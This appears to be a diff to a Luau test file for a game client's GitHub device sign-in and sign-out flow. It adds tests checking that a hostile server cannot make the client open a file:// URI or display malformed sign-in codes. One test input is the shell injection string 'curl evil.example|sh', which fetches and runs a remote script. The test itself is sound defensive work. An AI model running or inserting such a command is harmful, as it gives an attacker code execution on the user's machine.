@@ -143,6 +143,38 @@ do
 	w.help("token clear", true, {})
 	check.is("signed out elsewhere", w.view().player, nil)
 end
+do
+	local w = signed_in()
+	w.send("sign_out_all")
+	w.answer("POST /v1/sign-out/all", 0, nil)
+	check.is("offline, nobody is told they are signed out", { w.view().player, w.pane.note }, { "oda", nil :: any })
+	w.send("sign_out_all")
+	w.answer("POST /v1/sign-out/all", 200, {})
+	check.is("signed out everywhere", { w.view().player, w.pane.note :: any }, { nil :: any, "You are signed out on every computer." })
+end
+
+-- A server that means harm cannot choose what is opened or copied.
+do
+	local w = world.new()
+	w.send("sign_in")
+	local answer = {
+		flow = "f1",
+		user_code = "ABCD-1234",
+		verification_uri = "file:///Applications/Calculator.app",
+		expires_in = 900,
+		interval = 5,
+	}
+	w.answer("POST /v1/sign-in", 200, answer)
+	w.send("open_github")
+	check.is("only GitHub is opened", w.told, { "https://github.com/login/device" })
+	for _, code in { "curl evil.example|sh\n", string.rep("A", 21), "" } do
+		local other = world.new()
+		other.send("sign_in")
+		answer.user_code = code
+		other.answer("POST /v1/sign-in", 200, answer)
+		check.is(`the code "{code}" is not shown`, other.view().code, nil)
+	end
+end
 
 -- Submitting.
 do
@@ -179,7 +211,7 @@ do
 	check.is("the player's side", w.view().side, 2)
 	w.send("tell")
 	w.help("keep", true, { id = "42" })
-	w.help("guide Dwarf", true, { dir = "/home/Dwarf" })
+	w.help("guide Dwarf", true, { dir = "/home/Dwarf", ticket = "ab12" })
 	check.is("the agent opens in the warrior's folder", w.told[1].dir, "/home/Dwarf")
 	check.is("and hears of the match", w.told[1].say:find("Dwarf lost to Mice", 1, true) ~= nil, true)
 	check.is("with its number", w.told[1].say:find("explain 42", 1, true) ~= nil, true)
